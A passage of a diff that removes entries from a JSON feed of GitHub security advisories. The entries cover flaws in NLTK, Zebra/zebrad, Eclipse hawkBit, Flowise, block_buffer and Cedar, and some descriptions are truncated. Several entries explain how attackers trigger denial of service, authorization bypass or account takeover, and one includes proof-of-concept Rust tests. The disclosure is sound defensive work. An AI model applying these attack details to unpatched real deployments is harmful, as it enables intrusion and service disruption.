-      "publishedAt": "2026-11-13T12:31:17Z",
-      "updatedAt": "2026-11-13T21:07:40Z",
-      "url": "https://github.com/advisories/GHSA-rg32-vgf9-927c",
-      "references": [
-        "https://github.com/nltk/nltk/security/advisories/GHSA-ffr9-mgrr-wcvr",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-126300",
-        "https://www.vulncheck.com/advisories/nltk-from-3.2.5-before-3.10.4-cpu-exhaustion-via-treebankwordtokenizer-span-tokenize",
-        "https://github.com/advisories/GHSA-rg32-vgf9-927c"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "nltk",
-          "lt": "3.10.4",
-          "id": "GHSA-rg32-vgf9-927c",
-          "ghsaId": "GHSA-rg32-vgf9-927c",
-          "cwe": "CWE-407",
-          "sev": "medium",
-          "note": "Duplicate Advisory: Quadratic CPU exhaustion in TreebankWordTokenizer.span_tokenize via list.pop(0) in quote-restore loop"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-4hvg-fv5c-9936",
-      "ghsaId": "GHSA-4hvg-fv5c-9936",
-      "cve": null,
-      "cwe": "CWE-400",
-      "sev": "high",
-      "summary": "Duplicate Advisory: Unbounded CPU consumption in NLTK SteppingRecursiveDescentParser.parse() with ambiguous or self-embedding grammars",
-      "description": "## Duplicate Advisory\n\nThis advisory has been withdrawn because it is a duplicate of GHSA-8fx7-8jr8-84rv. This link is maintained to preserve external references.\n\n## Original Description\nNLTK before 3.10.4 contains an uncontrolled resource consumption vulnerability in SteppingRecursiveDescentParser.parse() that lacks any max_time deadline or step limit. Attackers influencing the grammar can supply an ambiguous self-embedding grammar and short token input to force unbounded top-down search, pinning CPU cores and exhausting worker pools.",
-      "publishedAt": "2026-11-13T12:31:17Z",
-      "updatedAt": "2026-11-13T20:57:56Z",
-      "url": "https://github.com/advisories/GHSA-4hvg-fv5c-9936",
-      "references": [
-        "https://github.com/nltk/nltk/security/advisories/GHSA-8fx7-8jr8-84rv",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-126303",
-        "https://www.vulncheck.com/advisories/nltk-before-3.10.4-denial-of-service-via-steppingrecursivedescentparser-parse",
-        "https://github.com/advisories/GHSA-4hvg-fv5c-9936"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "nltk",
-          "le": "3.10.3",
-          "id": "GHSA-4hvg-fv5c-9936",
-          "ghsaId": "GHSA-4hvg-fv5c-9936",
-          "cwe": "CWE-400",
-          "sev": "high",
-          "note": "Duplicate Advisory: Unbounded CPU consumption in NLTK SteppingRecursiveDescentParser.parse() with ambiguous or self-embedding grammars"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-7r4r-6ppg-7ff8",
-      "ghsaId": "GHSA-7r4r-6ppg-7ff8",
-      "cve": null,
-      "cwe": "CWE-59",
-      "sev": "high",
-      "summary": "Duplicate Advisory: Symlink escape in YCOECorpusReader lets a psd/pos directory symlink read files outside the corpus root within the data sandbox",
-      "description": "## Duplicate Advisory\n\nThis advisory has been withdrawn because it is a duplicate of GHSA-qg35-44qx-7vrr. This link is maintained to preserve external references.\n\n## Original Description\nNLTK from 3.10.0 before 3.10.4 contains a symlink escape vulnerability in YCOECorpusReader that allows attackers to read files outside the corpus root by planting psd or pos directory symlinks. Attackers controlling a YCOE corpus can make parsed_sents() and tagged_words() return file content from other corpora or temporary files within the NLTK data sandbox.",
-      "publishedAt": "2026-11-13T12:31:17Z",
-      "updatedAt": "2026-11-13T20:54:34Z",
-      "url": "https://github.com/advisories/GHSA-7r4r-6ppg-7ff8",
-      "references": [
-        "https://github.com/nltk/nltk/security/advisories/GHSA-qg35-44qx-7vrr",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-126304",
-        "https://www.vulncheck.com/advisories/nltk-3.10.0-before-3.10.4-symlink-escape-in-ycoecorpusreader",
-        "https://github.com/advisories/GHSA-7r4r-6ppg-7ff8"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "nltk",
-          "lt": "3.10.4",
-          "id": "GHSA-7r4r-6ppg-7ff8",
-          "ghsaId": "GHSA-7r4r-6ppg-7ff8",
-          "cwe": "CWE-59",
-          "sev": "high",
-          "note": "Duplicate Advisory: Symlink escape in YCOECorpusReader lets a psd/pos directory symlink read files outside the corpus root within the data sandbox"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-cwfq-rfcr-8hmp",
-      "ghsaId": "GHSA-cwfq-rfcr-8hmp",
-      "cve": null,
-      "cwe": "CWE-354",
-      "sev": "critical",
-      "summary": "Zebra's Transparent SIGHASH_SINGLE Handling Diverges from zcashd for Corresponding Outputs",
-      "description": "# `Zebra` Transparent `SIGHASH_SINGLE` Corresponding-Output Handling Diverges From `zcashd`\n\n### Summary\nFor V5+ transparent spends, `Zebra` and `zcashd` disagree on the same consensus rule: `SIGHASH_SINGLE` must fail when the input index has no corresponding output. `zcashd` treats this as consensus-invalid under ZIP-244, while `Zebra`'s transparent verification path computes a digest for the missing-output case instead of failing.\n\nThe result is a direct block-validity split. A malformed V5 transparent transaction can be accepted by `Zebra`, retained in `Zebra`'s mempool, selected into `Zebra` `getblocktemplate`, mined into a block, and then rejected by `zcashd`.\n\n### Details\nValidated code revisions used during analysis:\n\n- `zcashd`: `2c63e9aa08cb170b0feb374161bea94720c3e1f5`\n- `Zebra`: `a905fa19e3a91c7b4ead331e2709e6dec5db12cb`\n\nScope note:\n\n- earlier triage material grouped pre-V5 and V5 behavior together;\n- re-execution on the pinned revisions did not reproduce the claimed pre-V5 / V4 reject-side behavior;\n- this advisory therefore covers the V5+ / ZIP-244 variant only.\n\n`zcashd` side:\n\n- Transparent scripts in blocks are checked through `TransactionSignatureChecker::CheckSig()` and `SignatureHash()`: [`zcash/src/script/interpreter.cpp`](https://github.com/zcash/zcash/blob/2c63e9aa08cb170b0feb374161bea94720c3e1f5/src/script/interpreter.cpp#L1386-L1407).\n- In the ZIP-244 branch, `SignatureHash()` explicitly throws when `SIGHASH_SINGLE` or `SIGHASH_SINGLE|ANYONECANPAY` is used with `nIn >= txTo.vout.size()`: [`zcash/src/script/interpreter.cpp`](https://github.com/zcash/zcash/blob/2c63e9aa08cb170b0feb374161bea94720c3e1f5/src/script/interpreter.cpp#L1221-L1259).\n- `CheckSig()` catches that exception and returns `false`, causing the transparent script to fail.\n\n`Zebra` side:\n\n- V5 transparent inputs route into the same FFI-based transparent script verifier used for block validation: [`zebra/zebra-consensus/src/transaction.rs`](https://github.com/ZcashFoundation/zebra/blob/a905fa19e3a91c7b4ead331e2709e6dec5db12cb/zebra-consensus/src/transaction.rs#L989-L1098).\n- `Zebra` converts the decoded hash type and asks its Rust sighash engine for a digest without adding the corresponding-output pre-check that `zcashd` enforces first: [`zebra/zebra-script/src/lib.rs`](https://github.com/ZcashFoundation/zebra/blob/a905fa19e3a91c7b4ead331e2709e6dec5db12cb/zebra-script/src/lib.rs#L160-L175), [`zebra/zebra-chain/src/primitives/zcash_primitives.rs`](https://github.com/Zca",
-      "publishedAt": "2026-05-07T21:02:30Z",
-      "updatedAt": "2026-11-13T02:44:10Z",
-      "url": "https://github.com/advisories/GHSA-cwfq-rfcr-8hmp",
-      "references": [
-        "https://github.com/ZcashFoundation/zebra/security/advisories/GHSA-cwfq-rfcr-8hmp",
-        "https://github.com/ZcashFoundation/zebra/releases/tag/v4.4.0",
-        "https://github.com/advisories/GHSA-cwfq-rfcr-8hmp"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "cargo",
-          "name": "zebrad",
-          "lt": "4.4.0",
-          "id": "GHSA-cwfq-rfcr-8hmp",
-          "ghsaId": "GHSA-cwfq-rfcr-8hmp",
-          "cwe": "CWE-354",
-          "sev": "critical",
-          "note": "Zebra's Transparent SIGHASH_SINGLE Handling Diverges from zcashd for Corresponding Outputs"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-c8w6-x74f-vmg3",
-      "ghsaId": "GHSA-c8w6-x74f-vmg3",
-      "cve": null,
-      "cwe": "CWE-20",
-      "sev": "medium",
-      "summary": "zebrad vulnerable to full node denial of service via crafted Sapling receiver in z_listunifiedreceivers",
-      "description": "### Am I affected\n\nYou are affected if:\n\n1. You run `zebrad` up to and including `v4.4.1`.\n2. Your `zebrad.toml` sets `rpc.listen_addr` to a TCP address (RPC server is enabled).\n3. An attacker can authenticate to the RPC endpoint. With the default `enable_cookie_auth = true`, this requires the attacker to read the `.cookie` file (typically local access). With `enable_cookie_auth = false`, any network client reaching the RPC port can trigger it.\n\n### Summary\n\nThe `z_listunifiedreceivers` RPC handler panics when processing a structurally valid Unified Address whose Sapling receiver carries 43 bytes that fail cryptographic validation (`sapling_crypto::PaymentAddress::from_bytes` returns `None` for non-subgroup Jubjub points). The handler calls `.expect(\"using data already decoded as valid\")` on the fallible result. Because Zebra's release profile sets `panic = \"abort\"`, the panic terminates the entire node process, not just the RPC task.\n\n### Details\n\n`zcash_address::unified::Encoding::decode` validates only the structural envelope of a Unified Address (F4Jumble, bech32m, typecode ordering, 43-byte length for Sapling). It does not validate that the embedded `pk_d` is a valid Jubjub subgroup point or that the diversifier produces a valid `g_d` preimage.\n\nAt `zebra-rpc/src/methods.rs:2893`, the handler calls `Address::try_from_sapling(network, data)`, which delegates to `sapling_crypto::PaymentAddress::from_bytes`. When `from_bytes` returns `None` (most random 32-byte strings fail the subgroup check), the `.expect()` fires and the process aborts.\n\nThe same crate already handles this correctly in `try_from_unified` at `zebra-chain/src/primitives/address.rs:99-110`, which returns `Err` when `from_bytes` fails. The vulnerable code path bypasses this validated route.\n\n### Patches\n\nzebra-rpc 8.0.0 and zebrad 4.5.0.\n\nReplace `.expect()` with `.map_err(|e| ErrorObject::owned(...))` for proper error propagation, or route through the existing `try_from_unified` path which already handles this case correctly.\n\n### Workarounds\n\n- Disable the RPC server by removing `rpc.listen_addr` from `zebrad.toml`.\n- Ensure `enable_cookie_auth = true` (the default) and restrict filesystem access to the `.cookie` file.\n- Place a reverse proxy in front of the RPC port that rejects `z_listunifiedreceivers` calls with untrusted address parameters.\n\n### Impact\n\nA single authenticated RPC request terminates the `zebrad` process. The attack is repeatable on restart (the same request triggers ",
-      "publishedAt": "2026-07-02T19:37:58Z",
-      "updatedAt": "2026-11-13T02:44:03Z",
-      "url": "https://github.com/advisories/GHSA-c8w6-x74f-vmg3",
-      "references": [
-        "https://github.com/ZcashFoundation/zebra/security/advisories/GHSA-c8w6-x74f-vmg3",
-        "https://github.com/ZcashFoundation/zebra/blob/d4cd662c716382f6397d2a730148025a1ca79fec/Cargo.toml#L305",
-        "https://github.com/ZcashFoundation/zebra/blob/d4cd662c716382f6397d2a730148025a1ca79fec/zebra-rpc/src/methods.rs#L2867-L2914",
-        "https://github.com/advisories/GHSA-c8w6-x74f-vmg3"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "cargo",
-          "name": "zebra-rpc",
-          "lt": "8.0.0",
-          "id": "GHSA-c8w6-x74f-vmg3",
-          "ghsaId": "GHSA-c8w6-x74f-vmg3",
-          "cwe": "CWE-20",
-          "sev": "medium",
-          "note": "zebrad vulnerable to full node denial of service via crafted Sapling receiver in z_listunifiedreceivers"
-        },
-        {
-          "ecosystem": "cargo",
-          "name": "zebrad",
-          "lt": "4.5.0",
-          "id": "GHSA-c8w6-x74f-vmg3",
-          "ghsaId": "GHSA-c8w6-x74f-vmg3",
-          "cwe": "CWE-20",
-          "sev": "medium",
-          "note": "zebrad vulnerable to full node denial of service via crafted Sapling receiver in z_listunifiedreceivers"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-f3j8-8ggq-f9x2",
-      "ghsaId": "GHSA-f3j8-8ggq-f9x2",
-      "cve": null,
-      "cwe": "CWE-284",
-      "sev": "medium",
-      "summary": "Duplicate Advisory: Privilege Escalation in Eclipse hawkBit DDI allows Tenant-Isolated Firmware Exfiltration",
-      "description": "### Duplicate Advisory\nThis advisory has been withdrawn because it is a duplicate of GHSA-92r3-p8c2-3fpx. This link is maintained to preserve external references.\n\n### Original Description\nIn Eclipse hawkBit versions 1.0.3 and prior, a privilege escalation vulnerability (CWE-284 / CWE-862) has been identified in the Direct Device Integration (DDI) Controller.\n\n\n\nThis vulnerability allows an authenticated device to escalate its permissions and bypass the strict boundaries of its assigned updates. Under normal operation, a device should be restricted strictly to the specific firmware artifacts explicitly assigned to it. However, this flaw enables any authenticated device to bypass this restriction and download any firmware artifact within the same tenant.\n\n\n\nThis is not an authentication bypass; the requesting device must possess valid credentials for its respective tenant. Instead, the issue stems from a flaw in object-level authorization validation.\n\n\n\nA related, lower-severity helper issue exists in the listing software modules artifacts metadata endpoint. This endpoint does not enforce assignment checks, enabling an authenticated device to list and enumerate available firmware artifacts, which can facilitate targeted exfiltration using the main download authorization bypass.",
-      "publishedAt": "2026-07-21T18:31:02Z",
-      "updatedAt": "2026-11-06T18:06:45Z",
-      "url": "https://github.com/advisories/GHSA-f3j8-8ggq-f9x2",
-      "references": [
-        "https://github.com/eclipse-hawkbit/hawkbit/security/advisories/GHSA-92r3-p8c2-3fpx",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-16454",
-        "https://gitlab.eclipse.org/security/cve-assignment/-/work_items/196",
-        "https://github.com/advisories/GHSA-f3j8-8ggq-f9x2"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "maven",
-          "name": "org.eclipse.hawkbit:hawkbit-ddi-resource",
-          "lt": "1.0.4",
-          "id": "GHSA-f3j8-8ggq-f9x2",
-          "ghsaId": "GHSA-f3j8-8ggq-f9x2",
-          "cwe": "CWE-284",
-          "sev": "medium",
-          "note": "Duplicate Advisory: Privilege Escalation in Eclipse hawkBit DDI allows Tenant-Isolated Firmware Exfiltration"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-mgrx-3hqw-485h",
-      "ghsaId": "GHSA-mgrx-3hqw-485h",
-      "cve": null,
-      "cwe": "CWE-287",
-      "sev": "critical",
-      "summary": "Duplicate Advisory: INVITED users auto-promoted via SSO email match (invite-token bypass)",
-      "description": "### Duplicate Advisory\nThis advisory has been withdrawn because it is a duplicate of GHSA-vf3j-89vf-r697. This link is maintained to preserve external references.\n\n### Original Description\nFlowise through 3.1.4 (Enterprise/platform mode with SSO enabled) contains an authentication bypass in the SSO login path. When an SSO callback arrives with an email matching a user whose status is INVITED, verifyAndLogin (SSOBase.ts:80-94) copies the user record from the database — including the server-stored single-use invitation tempToken — into the data passed to AccountService.register(). The register handler's token lookup, email match, and expiry checks therefore pass trivially against the server's own token instead of a caller-supplied one, and the account and its organization membership are flipped to ACTIVE. As a result, anyone able to authenticate at any configured SSO provider using a pending invitee's email address as the email claim can take over that invitation and obtain the invited user's access to the organization without ever possessing the emailed invitation token, for as long as the invitation is valid (24 hours by default). At the time of the advisory no patched version was available.",
-      "publishedAt": "2026-09-26T15:31:13Z",
-      "updatedAt": "2026-11-05T15:18:09Z",
-      "url": "https://github.com/advisories/GHSA-mgrx-3hqw-485h",
-      "references": [
-        "https://github.com/FlowiseAI/Flowise/security/advisories/GHSA-vf3j-89vf-r697",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-100606",
-        "https://www.vulncheck.com/advisories/flowise-through-3.1.4-authentication-bypass-via-sso-email-match",
-        "https://github.com/advisories/GHSA-mgrx-3hqw-485h"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "flowise",
-          "lt": "3.1.4",
-          "id": "GHSA-mgrx-3hqw-485h",
-          "ghsaId": "GHSA-mgrx-3hqw-485h",
-          "cwe": "CWE-287",
-          "sev": "critical",
-          "note": "Duplicate Advisory: INVITED users auto-promoted via SSO email match (invite-token bypass)"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-qwgh-2vcv-g2f7",
-      "ghsaId": "GHSA-qwgh-2vcv-g2f7",
-      "cve": null,
-      "cwe": "CWE-119",
-      "sev": "medium",
-      "summary": "block_buffer: panic corrupts inline buffer position",
-      "description": "### Summary\n\nA caught panic may leave the cursor position of `EagerBuffer` or `ReadBuffer` in a corrupted state; this in turn allows out-of-bounds reads/writes.\n\n### Details & PoC\n\nThe following two tests fail miri:\n\n```rust\n#[cfg(miri)]\n#[test]\nfn eager_digest_blocks_panic_corrupts_inline_position() {\n    // `EagerBuffer` stores its cursor in the last byte of the internal block.\n    // When `digest_blocks` completes a previously partial block, it overwrites\n    // that byte with input data before invoking the caller-provided `compress`\n    // callback. If the callback panics, safe code can catch the panic and keep\n    // using the buffer while its cursor byte no longer satisfies the internal\n    // `pos < block_size` invariant. Under Miri this `get_pos` call reaches the\n    // `unreachable_unchecked` used for the assumed-valid cursor.\n    let mut buf = EagerBuffer::<U4>::new(&[1, 2]);\n\n    let _ = std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| {\n        buf.digest_blocks(&[3, 0xff], |_| panic!(\"simulated compression failure\"));\n    }));\n\n    let _ = buf.get_pos();\n}\n\n#[cfg(miri)]\n#[test]\nfn read_buffer_generator_panic_corrupts_inline_position() {\n    // `ReadBuffer` stores its cursor in `buffer[0]`, but `write_block` gives\n    // `gen_block` mutable access to the whole internal block before restoring\n    // `buffer[0]` to a valid cursor. If `gen_block` writes an arbitrary first\n    // byte and panics, safe code can catch the panic and later observe an\n    // invalid cursor. Under Miri this `get_pos` call reaches the\n    // `unreachable_unchecked` used for the assumed-valid cursor.\n    let mut buf = ReadBuffer::<U4>::default();\n\n    let _ = std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| {\n        buf.write_block(\n            1,\n            |block| {\n                block[0] = 0xff;\n                panic!(\"simulated block generation failure\");\n            },\n            |_| {},\n        );\n    }));\n\n    let _ = buf.get_pos();\n}\n```\n\nThey fail on an `unreachable_unchecked!()` under the invariant for the `pos` to always be within bounds of the block.\n\n### Impact\n\nWhile the byte that overwrites `pos` may come from untrusted input and is therefore attacker-controlled, this still relies on the surrounding code catching the panic and carrying on, which should be uncommon in practice.\n\nFor this to be exploitable, the attacker also needs a way to trigger a panic here; I have not investigated how feasible that is.\n\n### Credits\n\nThe issue was disco",
-      "publishedAt": "2026-08-19T19:15:34Z",
-      "updatedAt": "2026-10-30T15:32:34Z",
-      "url": "https://github.com/advisories/GHSA-qwgh-2vcv-g2f7",
-      "references": [
-        "https://github.com/RustCrypto/utils/security/advisories/GHSA-qwgh-2vcv-g2f7",
-        "https://github.com/RustCrypto/utils/releases/tag/block-buffer-v0.12.1",
-        "https://github.com/advisories/GHSA-qwgh-2vcv-g2f7"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "cargo",
-          "name": "block_buffer",
-          "ge": "0.11.0",
-          "lt": "0.12.1",
-          "id": "GHSA-qwgh-2vcv-g2f7",
-          "ghsaId": "GHSA-qwgh-2vcv-g2f7",
-          "cwe": "CWE-119",
-          "sev": "medium",
-          "note": "block_buffer: panic corrupts inline buffer position"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-c33x-vcv4-vg3g",
-      "ghsaId": "GHSA-c33x-vcv4-vg3g",
-      "cve": null,
-      "cwe": "CWE-20",
-      "sev": "low",
-      "summary": "Cedar: JSON template is in scope missing slot-id validation allows link panic and decision divergence",
-      "description": "Cedar users must be using all of the following features to be affected by this advisory: JSON format policies, policy templates, and the `is in` scope condition. This advisory only affects JSON-formatted Cedar policy templates containing `is in` scope conditions that are **malformed** according to the Cedar syntax. It does **not** affect syntactically well-formed policies.\n\nUsers of Cedar who author policies in the JSON format were able to write Cedar policies using the `is in` condition with an incorrect slot identifier in the principal and resource scope constraints (e.g., `?principal` in the resource scope constraint) even though this is not allowed when parsing policies from the Cedar policy syntax. Internally, the slot identifiers were silently corrected (e.g. `?resource` is placed in the resource scope constraint). \n\nIf the policy contains *exactly one slot* in either the principal or resource position, then any attempt to create a linked policy from the template results in an error: the internal representation of the template does not contain the slot identifier as written in the malformed JSON policy (it has been corrected silently), so attempting to fill that slot is an error. If instead the template is linked using slot identifier expected internally (i.e., not what is written in the JSON template), the linking will initially succeed, but a subsequent invariant violation will cause a panic.\n\nWhen the template contains *slots in both the principal and resource* position, then both slots will be present in the internal representation: linking succeeds, but with each slot bound to the value intended for the other (the silent correction). The linked policy is then semantically different from the malformed policy the user intended, and any subsequent authorization decision made against that policy may lead to accesses being unintentionally allowed or denied.\n\nConcretely, consider the following JSON format policy template intended to deny users in a particular project from accessing documents with a particular classification.\n```\n{\n  \"effect\": \"forbid\",\n  \"principal\": {\n    \"op\": \"is\",\n    \"entity_type\": \"User\",\n    \"in\": { \"slot\": \"?resource\" }\n  },\n  \"action\": { \"op\": \"All\" },\n  \"resource\": {\n    \"op\": \"is\",\n    \"entity_type\": \"Doc\",\n    \"in\": { \"slot\": \"?principal\" }\n  },\n  \"conditions\": []\n}\n```\n\nLinked with `?principal = Classification::\"topsecret\"` and `?resource = Project::\"alpha\"`, the author expects to create the policy:\n```\nforbid(principal i",
-      "publishedAt": "2026-10-29T16:35:04Z",
-      "updatedAt": "2026-10-29T16:35:08Z",
-      "url": "https://github.com/advisories/GHSA-c33x-vcv4-vg3g",
-      "references": [
-        "https://github.com/cedar-policy/cedar/security/advisories/GHSA-c33x-vcv4-vg3g",
-        "https://github.com/advisories/GHSA-c33x-vcv4-vg3g"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "cargo",
-          "name": "cedar-policy",
-          "ge": "4.0.0",
-          "lt": "4.11.1",
-          "id": "GHSA-c33x-vcv4-vg3g",
-          "ghsaId": "GHSA-c33x-vcv4-vg3g",
-          "cwe": "CWE-20",
-          "sev": "low",
-          "note": "Cedar: JSON template is in scope missing slot-id validation allows link panic and decision divergence"
-        },
-        {
-          "ecosystem": "cargo",
-          "name": "cedar-policy",
-          "ge": "3.0.0",
-          "lt": "3.4.3",
-          "id": "GHSA-c33x-vcv4-vg3g",
-          "ghsaId": "GHSA-c33x-vcv4-vg3g",
-          "cwe": "CWE-20",
-          "sev": "low",
-          "note": "Cedar: JSON template is in scope missing slot-id validation allows link panic and decision divergence"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "@cedar-policy/cedar-wasm",
-          "ge": "4.0.1",
-          "lt": "4.11.1",
-          "id": "GHSA-c33x-vcv4-vg3g",
-          "ghsaId": "GHSA-c33x-vcv4-vg3g",
-          "cwe": "CWE-20",
-          "sev": "low",
-          "note": "Cedar: JSON template is in scope missing slot-id validation allows link panic and decision divergence"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "@cedar-policy/cedar-wasm",
-          "ge": "3.2.0",
-          "lt": "3.4.3",
-          "id": "GHSA-c33x-vcv4-vg3g",
-          "ghsaId": "GHSA-c33x-vcv4-vg3g",
-          "cwe": "CWE-20",
-          "sev": "low",
-          "note": "Cedar: JSON template is in scope missing slot-id validation allows link panic and decision divergence"
         }
       ],
       "kev": false,
